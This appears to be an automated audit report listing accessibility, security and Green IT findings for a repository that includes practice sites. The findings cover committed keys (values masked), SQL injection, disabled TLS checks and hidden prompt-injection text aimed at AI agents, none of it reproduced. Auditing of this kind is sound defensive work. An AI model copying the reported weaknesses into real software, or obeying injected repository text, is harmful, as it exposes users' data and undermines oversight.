@@ -1,0 +1,578 @@
+<!DOCTYPE html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><title>Audit report: prisme-self</title><style>
+:root{--bg:#fff;--fg:#1a1a1a;--muted:#4a4a4a;--line:#c8c8c8;--accent:#0b4f9c;--crit:#9b1c1c;--maj:#7a4b00;--min:#2f4f2f;--code:#f3f3f3}
+@media (prefers-color-scheme:dark){:root{--bg:#121212;--fg:#ececec;--muted:#c4c4c4;--line:#444;--accent:#8cc4ff;--crit:#ff9b9b;--maj:#ffd27a;--min:#a8e0a8;--code:#1f1f1f}}
+@media (prefers-reduced-motion:reduce){*{scroll-behavior:auto!important;transition:none!important}}
+*{box-sizing:border-box}html{font-size:100%}
+body{margin:0 auto;max-width:72rem;padding:1rem;background:var(--bg);color:var(--fg);font:1rem/1.55 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif}
+a{color:var(--accent)}a:focus-visible,summary:focus-visible{outline:3px solid var(--accent);outline-offset:2px}
+.skip{position:absolute;left:-999px}.skip:focus{left:1rem;top:1rem;background:var(--bg);padding:.5rem;z-index:1}
+h1{font-size:1.8rem;line-height:1.2}h2{font-size:1.4rem;margin-top:2.2rem;border-bottom:1px solid var(--line)}h3{font-size:1.1rem}
+table{border-collapse:collapse;width:100%;margin:.5rem 0 1rem}caption{text-align:left;font-weight:600;padding:.3rem 0}
+th,td{border:1px solid var(--line);padding:.35rem .5rem;text-align:left;vertical-align:top}th{background:var(--code)}
+td.n{text-align:right}code{background:var(--code);padding:0 .2rem;border-radius:3px;overflow-wrap:anywhere;font-size:.92em}
+pre{background:var(--code);padding:.6rem;overflow-x:auto;font-size:.88rem}
+details{border:1px solid var(--line);border-radius:4px;padding:.3rem .6rem;margin:.4rem 0}summary{cursor:pointer;font-weight:600}
+.critical{color:var(--crit)}.major{color:var(--maj)}.minor{color:var(--min)}.muted{color:var(--muted)}
+.sev{font-weight:700;text-transform:uppercase;font-size:.85em}
+</style></head><body>
+<a class="skip" href="#main">Skip to the findings</a>
+<header><h1>Audit report: prisme-self</h1><p class="muted">Generated on 2026-12-04 12:40 by Prisme (backend: claude:opus -&gt; ollama:qwen3.5:4b), commit <code>3d3f46f</code>. Full details: REPORT.md, findings.json, findings.sarif.</p>
+</header>
+<nav aria-label="Sections"><ul><li><a href="#accessibility">Accessibility (43)</a></li><li><a href="#security">Security (68)</a></li><li><a href="#green">Green IT (52)</a></li><li><a href="#confirm">To be confirmed</a></li><li><a href="#coverage">Coverage</a></li></ul></nav>
+<main id="main"><h2 id="summary">Summary</h2>
+<table><caption>Findings per axis and severity</caption><thead><tr><th scope="col">Axis</th><th scope="col">Critical</th><th scope="col">Major</th><th scope="col">Minor</th><th scope="col">Total</th><th scope="col">Grade</th></tr></thead><tbody>
+<tr><th scope="row">Accessibility</th><td class="n">4</td><td class="n">27</td><td class="n">12</td><td class="n">43</td><td>E (critical)</td></tr>
+<tr><th scope="row">Security</th><td class="n">14</td><td class="n">31</td><td class="n">23</td><td class="n">68</td><td>E (critical)</td></tr>
+<tr><th scope="row">Green IT</th><td class="n">0</td><td class="n">13</td><td class="n">39</td><td class="n">52</td><td>D (poor)</td></tr>
+</tbody></table>
+<p><strong>Threat model</strong>: web application with server code; 2 server routes; authentication in the code; personal data collected (adresse, email, naissance, name, nom, password, prenom, tel). Severity adjusted for 6 raised finding(s), one level at most, reason on each finding; secrets are never adjusted.</p>
+<h2 id="accessibility">Accessibility (43 findings)</h2>
+<details><summary><span class="sev critical">critical</span> Clickable element not usable with a keyboard <span class="muted">(4)</span></summary>
+<p><strong>Fix</strong>: Replace it with a native &lt;button type=&quot;button&quot;&gt;, or &lt;a href&gt; if it navigates: focus, Enter and Space and the role then come for free, with no ARIA or tabindex to add.</p>
+<p class="muted">References: RGAA 7.3, WCAG 2.1.1 (A)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/index.html#L40"><code>targets/audit-00-echauffement/index.html:40</code></a>: &lt;div&gt; handles clicks but is not a native button or link (missing: tabindex, role, key handler). <a href="patches/f3c0f848ba.diff">proven patch</a></li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L19"><code>targets/audit-01-vitrine/index.html:19</code></a>: &lt;div&gt; handles clicks but is not a native button or link (missing: tabindex, role, key handler). <a href="patches/192caae5a3.diff">proven patch</a></li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L50"><code>targets/audit-01-vitrine/index.html:50</code></a>: &lt;div&gt; handles clicks but is not a native button or link (missing: tabindex, role, key handler). <a href="patches/6cc3ff564d.diff">proven patch</a></li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L52"><code>targets/audit-01-vitrine/index.html:52</code></a>: &lt;div&gt; handles clicks but is not a native button or link (missing: tabindex, role, key handler). <a href="patches/d139874c96.diff">proven patch</a></li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Insufficient text contrast <span class="muted">(5)</span></summary>
+<p><strong>Fix</strong>: Reach a ratio of at least 4.5:1 (3:1 for large text).</p>
+<p class="muted">References: RGAA 3.2, WCAG 1.4.3 (AA)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/reports/vitrine-v13/AUDIT.html#L7"><code>reports/vitrine-v13/AUDIT.html:7</code></a>: &quot;a&quot;: text rgb(140, 196, 255) on rgb(245, 166, 35) (background of a.btn-secondaire), ratio 1.11:1 (minimum 4.5:1). <a href="patches/cf78608991.diff">suggested patch</a></li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/css/style.css#L101"><code>targets/audit-01-vitrine/css/style.css:101</code></a>: &quot;.btn-secondaire&quot;: text rgb(255, 255, 255) on rgb(245, 166, 35), ratio 2.03:1 (minimum 4.5:1).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/css/style.css#L239"><code>targets/audit-01-vitrine/css/style.css:239</code></a>: &quot;.mentions&quot;: text rgb(85, 85, 85) on rgb(51, 51, 51) (background of footer.pied), ratio 1.69:1 (minimum 4.5:1).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/css/style.css#L243"><code>targets/audit-01-vitrine/css/style.css:243</code></a>: &quot;.mentions a&quot;: text rgb(102, 102, 102) on rgb(51, 51, 51) (background of footer.pied), ratio 2.20:1 (minimum 4.5:1).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/css/style.css#L185"><code>targets/audit-01-vitrine/css/style.css:185</code></a>: &quot;.rouge&quot;: text rgb(208, 2, 27) on rgb(18, 18, 18) (background of body), ratio 3.31:1 (minimum 4.5:1).</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Page language not declared <span class="muted">(2)</span></summary>
+<p><strong>Fix</strong>: Add a lang attribute on &lt;html&gt;, for example &lt;html lang=&quot;en&quot;&gt;.</p>
+<p class="muted">References: RGAA 8.3, WCAG 3.1.1 (A)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/index.html#L2"><code>targets/audit-00-echauffement/index.html:2</code></a>: &lt;html&gt; <a href="patches/173b62d2d8.diff">proven patch</a></li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L2"><code>targets/audit-01-vitrine/index.html:2</code></a>: &lt;html&gt;</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Image without a text alternative <span class="muted">(5)</span></summary>
+<p><strong>Fix</strong>: Add an alt attribute that conveys what the image means, or alt=&quot;&quot; if it is decorative.</p>
+<p class="muted">References: RGAA 1.1, WCAG 1.1.1 (A)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/index.html#L13"><code>targets/audit-00-echauffement/index.html:13</code></a>: Image &quot;img/logo.png&quot; has no alt attribute. <a href="patches/2faba44dbd.diff">proven patch</a></li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/galerie.html#L28"><code>targets/audit-01-vitrine/galerie.html:28</code></a>: Image &quot;img/galerie-1.png&quot; has no alt attribute.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/galerie.html#L29"><code>targets/audit-01-vitrine/galerie.html:29</code></a>: Image &quot;img/galerie-2.png&quot; has no alt attribute.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/galerie.html#L30"><code>targets/audit-01-vitrine/galerie.html:30</code></a>: Image &quot;img/galerie-3.png&quot; has no alt attribute.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/galerie.html#L31"><code>targets/audit-01-vitrine/galerie.html:31</code></a>: Image &quot;img/galerie-4.png&quot; has no alt attribute.</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Form field without a label <span class="muted">(7)</span></summary>
+<p><strong>Fix</strong>: Associate a &lt;label for=&quot;id&quot;&gt; with the field (or use aria-label / aria-labelledby). A placeholder is not a label.</p>
+<p class="muted">References: RGAA 11.1, WCAG 1.3.1, 3.3.2, 4.1.2 (A)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/index.html#L49"><code>targets/audit-00-echauffement/index.html:49</code></a>: A placeholder is not a label. <a href="patches/b5388a75c1.diff">proven patch</a></li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L33"><code>targets/audit-01-vitrine/inscription.html:33</code></a>: A placeholder is not a label.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L34"><code>targets/audit-01-vitrine/inscription.html:34</code></a>: A placeholder is not a label.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L35"><code>targets/audit-01-vitrine/inscription.html:35</code></a>: A placeholder is not a label.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L47"><code>targets/audit-01-vitrine/inscription.html:47</code></a>: A placeholder is not a label.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L48"><code>targets/audit-01-vitrine/inscription.html:48</code></a>: A placeholder is not a label.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L49"><code>targets/audit-01-vitrine/inscription.html:49</code></a>: A placeholder is not a label.</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Focus indicator removed <span class="muted">(2)</span></summary>
+<p><strong>Fix</strong>: Do not remove the outline without providing a visible :focus-visible style.</p>
+<p class="muted">References: RGAA 10.7, WCAG 2.4.7 (AA)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/style.css#L64"><code>targets/audit-00-echauffement/style.css:64</code></a>: outline: none; <a href="patches/1368899a71.diff">proven patch</a></li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/css/style.css#L15"><code>targets/audit-01-vitrine/css/style.css:15</code></a>: outline: none;</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Zoom disabled by the viewport meta tag <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Remove user-scalable=no and maximum-scale=1 from the viewport meta tag.</p>
+<p class="muted">References: RGAA 10.4, WCAG 1.4.4 (AA)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L5"><code>targets/audit-01-vitrine/index.html:5</code></a>: &lt;meta name=&quot;viewport&quot; content=&quot;width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no&quot;&gt;</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Link without an accessible name <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Give the link some text (or an alt on the image inside it, or an aria-label).</p>
+<p class="muted">References: RGAA 6.2, WCAG 2.4.4 (A)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L18"><code>targets/audit-01-vitrine/index.html:18</code></a>: &lt;a href=&quot;index.html&quot;&gt;&lt;img src=&quot;img/logo.png&quot; class=&quot;logo&quot;&gt;&lt;/a&gt;</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Burger menu toggle lacks role, name, expanded state <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Use &lt;button type=&quot;button&quot; aria-controls=&quot;menu&quot; aria-expanded=&quot;false&quot; aria-label=&quot;Menu&quot;&gt;☰&lt;/button&gt;. Have basculerMenu() update aria-expanded each time it toggles the menu.</p>
+<p class="muted">References: RGAA 7.1, WCAG 4.1.2 (A)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L19"><code>targets/audit-01-vitrine/index.html:19</code></a>: This element opens and closes the menu, but it has no button role and no aria-expanded or aria-controls. basculerMenu() only toggles a CSS class. Its only name is the &quot;☰&quot; glyph. Screen reader users can&#x27;t tell what it does or whether the menu is open.</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Media playing automatically without controls <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Remove autoplay, or add controls and start muted.</p>
+<p class="muted">References: RGAA 4.10, RGAA 13.8, WCAG 1.4.2 (A), 2.2.2 (A)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L31"><code>targets/audit-01-vitrine/index.html:31</code></a>: &lt;video src=&quot;https://media.club-tilleuls.example/video/presentation-saison-4k.mp4&quot; autoplay loop muted playsinline&gt;&lt;/video&gt;</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Previous carousel control has no meaningful name <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Use &lt;button type=&quot;button&quot; aria-label=&quot;Actualité précédente&quot;&gt;&lt;span aria-hidden=&quot;true&quot;&gt;‹&lt;/span&gt;&lt;/button&gt;.</p>
+<p class="muted">References: RGAA 11.9, WCAG 4.1.2 (A)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L50"><code>targets/audit-01-vitrine/index.html:50</code></a>: The carousel&#x27;s &quot;previous&quot; control is labelled only by the &quot;‹&quot; character. Screen readers read it as a symbol or skip it, so the action isn&#x27;t announced.</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Next carousel control has no meaningful name <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Use &lt;button type=&quot;button&quot; aria-label=&quot;Actualité suivante&quot;&gt;&lt;span aria-hidden=&quot;true&quot;&gt;›&lt;/span&gt;&lt;/button&gt;.</p>
+<p class="muted">References: RGAA 11.9, WCAG 4.1.2 (A)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L52"><code>targets/audit-01-vitrine/index.html:52</code></a>: The carousel&#x27;s &quot;next&quot; control is labelled only by the &quot;›&quot; character. It has no accessible name that describes the action.</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Data table without header cells <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Mark the header row with &lt;th scope=&quot;col&quot;&gt; (row headers with &lt;th scope=&quot;row&quot;&gt;) and add a &lt;caption&gt;.</p>
+<p class="muted">References: RGAA 5.6, WCAG 1.3.1 (A)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L58"><code>targets/audit-01-vitrine/index.html:58</code></a>: The table has no &lt;th&gt;: screen readers cannot tell which column a cell belongs to.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Skipped heading level <span class="muted">(4)</span></summary>
+<p><strong>Fix</strong>: Keep heading levels in order (h1, then h2, h3...) without skipping one.</p>
+<p class="muted">References: RGAA 9.1, WCAG 1.3.1 (A), 2.4.6 (AA)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/index.html#L24"><code>targets/audit-00-echauffement/index.html:24</code></a>: Jumps from h1 to h4: level h2 is skipped.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L40"><code>targets/audit-01-vitrine/index.html:40</code></a>: html-validate heading-level: Multiple &lt;h1&gt; are not allowed</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L57"><code>targets/audit-01-vitrine/index.html:57</code></a>: Jumps from h1 to h3: level h2 is skipped.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L74"><code>targets/audit-01-vitrine/index.html:74</code></a>: Jumps from h3 to h5: level h4 is skipped.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Personal data field without autocomplete <span class="muted">(3)</span></summary>
+<p><strong>Fix</strong>: Add the matching autocomplete value (name, given-name, family-name, email, tel, street-address, postal-code, bday...) so browsers and assistive tools can fill the field in.</p>
+<p class="muted">References: RGAA 11.13, WCAG 1.3.5 (AA)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/index.html#L49"><code>targets/audit-00-echauffement/index.html:49</code></a>: Fields without autocomplete: email (email).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/contact.html#L39"><code>targets/audit-01-vitrine/contact.html:39</code></a>: Fields without autocomplete: nom (name), email (email).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L33"><code>targets/audit-01-vitrine/inscription.html:33</code></a>: Fields without autocomplete: nom (family-name), prenom (given-name), naissance (bday), email (email), telephone (tel), adresse (street-address).</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Iframe without a title <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Add a title attribute describing the frame content.</p>
+<p class="muted">References: RGAA 2.1, WCAG 4.1.2 (A)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/contact.html#L32"><code>targets/audit-01-vitrine/contact.html:32</code></a>: &lt;iframe class=&quot;carte&quot;</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Vague link text <span class="muted">(3)</span></summary>
+<p><strong>Fix</strong>: Replace &quot;click here&quot; or &quot;read more&quot; with text that describes the destination.</p>
+<p class="muted">References: RGAA 6.1, WCAG 2.4.4 (A)</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L76"><code>targets/audit-01-vitrine/index.html:76</code></a>: Link text: &quot;En savoir plus&quot;.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L81"><code>targets/audit-01-vitrine/index.html:81</code></a>: Link text: &quot;En savoir plus&quot;.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L86"><code>targets/audit-01-vitrine/index.html:86</code></a>: Link text: &quot;En savoir plus&quot;.</li>
+</ul></details>
+<h2 id="security">Security (68 findings)</h2>
+<details><summary><span class="sev critical">critical</span> Sensitive file committed (.env, private key...) <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Remove the file from the repository and its history, add it to .gitignore and rotate the secrets it contained.</p>
+<p class="muted">References: CWE-538, OWASP A02:2025 Security Misconfiguration</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/.env#L1"><code>.env:1</code></a>: This file usually holds secrets and should not be committed. <a href="patches/8d919a4cd1.diff">suggested patch</a></li>
+</ul></details>
+<details><summary><span class="sev critical">critical</span> SQL injection (query built by concatenation) <span class="muted">(2)</span></summary>
+<p><strong>Fix</strong>: Use parameterised queries (?, $1, %s placeholders) instead of concatenating input.</p>
+<p class="muted">References: CWE-89, OWASP A05:2025 Injection</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/agents/variants.py#L3"><code>audit/agents/variants.py:3</code></a>: Concatenated SQL query passed to the database driver. User input reaches this call. <a href="patches/e13094344c.diff">suggested patch</a></li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/test_review.py#L64"><code>tests/test_review.py:64</code></a>: Test code (never deployed): severity lowered one level. SQL query built by inserting a variable into the string. User input reaches this call. Same problem on 2 other line(s) of this test file.</li>
+</ul></details>
+<details><summary><span class="sev critical">critical</span> Weak hash algorithm for passwords <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Hash passwords with bcrypt, scrypt or Argon2 (salted), never MD5 or SHA-1.</p>
+<p class="muted">References: CWE-916, OWASP A04:2025 Cryptographic Failures</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/findings.py#L44"><code>audit/findings.py:44</code></a>: MD5 and SHA-1 are too fast and broken for passwords. Check where the data comes from. <a href="patches/9c67ed754f.diff">proven patch</a> <em>Raised from major by the threat model: the app handles personal data (adresse, email, naissance, name, nom, password, prenom, tel).</em></li>
+</ul></details>
+<details><summary><span class="sev critical">critical</span> TLS certificate verification disabled <span class="muted">(2)</span></summary>
+<p><strong>Fix</strong>: Keep certificate verification on (no verify=False, no rejectUnauthorized: false).</p>
+<p class="muted">References: CWE-295, OWASP A04:2025 Cryptographic Failures</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/references.py#L164"><code>audit/references.py:164</code></a>: TLS certificate verification is disabled. Check where the data comes from. <a href="patches/a6f16cc741.diff">suggested patch</a> <em>Raised from major by the threat model: the app handles personal data (adresse, email, naissance, name, nom, password, prenom, tel).</em></li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/rules/semgrep.yml#L184"><code>audit/rules/semgrep.yml:184</code></a>: TLS certificate verification is disabled. Check where the data comes from. <a href="patches/8adee27fe9.diff">proven patch</a> <em>Raised from major by the threat model: the app handles personal data (adresse, email, naissance, name, nom, password, prenom, tel).</em></li>
+</ul></details>
+<details><summary><span class="sev critical">critical</span> Secret or API key committed <span class="muted">(9)</span></summary>
+<p><strong>Fix</strong>: Revoke the secret now, remove it from the code and the git history, and load it from an environment variable or a vault.</p>
+<p class="muted">References: CWE-798</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/config.toml#L30"><code>config.toml:30</code></a>: Secret value assigned to &quot;api_key_env&quot; in plain text (value masked in this report).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/config.toml#L38"><code>config.toml:38</code></a>: Secret value assigned to &quot;api_key_env&quot; in plain text (value masked in this report).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/config.toml#L47"><code>config.toml:47</code></a>: Secret value assigned to &quot;api_key_env&quot; in plain text (value masked in this report).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/script.js#L1"><code>targets/audit-00-echauffement/script.js:1</code></a>: Google API key in plain text (value masked in this report).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/contact.html#L33"><code>targets/audit-01-vitrine/contact.html:33</code></a>: Google API key in plain text (value masked in this report).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/js/config.js#L4"><code>targets/audit-01-vitrine/js/config.js:4</code></a>: Google API key in plain text (value masked in this report).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/js/config.js#L5"><code>targets/audit-01-vitrine/js/config.js:5</code></a>: Secret value assigned to &quot;brevoApiKey&quot; in plain text (value masked in this report).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/js/config.js#L9"><code>targets/audit-01-vitrine/js/config.js:9</code></a>: Secret value assigned to &quot;motDePasseBenevoles&quot; in plain text (value masked in this report).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/test_llm.py#L101"><code>tests/test_llm.py:101</code></a>: Test code (never deployed): severity lowered one level. Secret value assigned to &quot;api_key_env&quot; in plain text (value masked in this report).</li>
+</ul></details>
+<details><summary><span class="sev critical">critical</span> Site served over plain HTTP <span class="muted">(2)</span></summary>
+<p><strong>Fix</strong>: Listen on 443 with TLS, redirect port 80 to HTTPS (return 301 https://$host$request_uri) and add Strict-Transport-Security.</p>
+<p class="muted">References: CWE-319, OWASP A04:2025 Cryptographic Failures</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/nginx.conf#L2"><code>targets/audit-01-vitrine/nginx.conf:2</code></a>: The server only listens on 80, without TLS or a redirect to HTTPS. <a href="patches/fd6ddfd17d.diff">proven patch</a> <em>Raised from major by the threat model: the app handles personal data (adresse, email, naissance, name, nom, password, prenom, tel).</em></li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/fixtures/site/nginx.conf#L2"><code>tests/fixtures/site/nginx.conf:2</code></a>: Test code (never deployed): severity lowered one level. The server only listens on 80, without TLS or a redirect to HTTPS. <em>Raised from minor by the threat model: the app handles personal data (adresse, email, naissance, name, nom, password, prenom, tel).</em></li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Hidden instruction aimed at AI agents (prompt injection) <span class="muted">(3)</span></summary>
+<p><strong>Fix</strong>: Remove this text: it tries to manipulate AI tools that read the repository.</p>
+<p class="muted">References: OWASP Top 10 for LLM Applications: LLM01 Prompt Injection</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/README.md#L68"><code>README.md:68</code></a>: Text meant to manipulate an AI agent reading this repository. Prisme ignores it and reports it.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/prompts.py#L6"><code>audit/prompts.py:6</code></a>: Text meant to manipulate an AI agent reading this repository. Prisme ignores it and reports it.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/test_outputs.py#L59"><code>tests/test_outputs.py:59</code></a>: Test code (never deployed): severity lowered one level. Text meant to manipulate an AI agent reading this repository. Prisme ignores it and reports it. Same problem on 1 other line(s) of this test file.</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> HTML injection / XSS <span class="muted">(7)</span></summary>
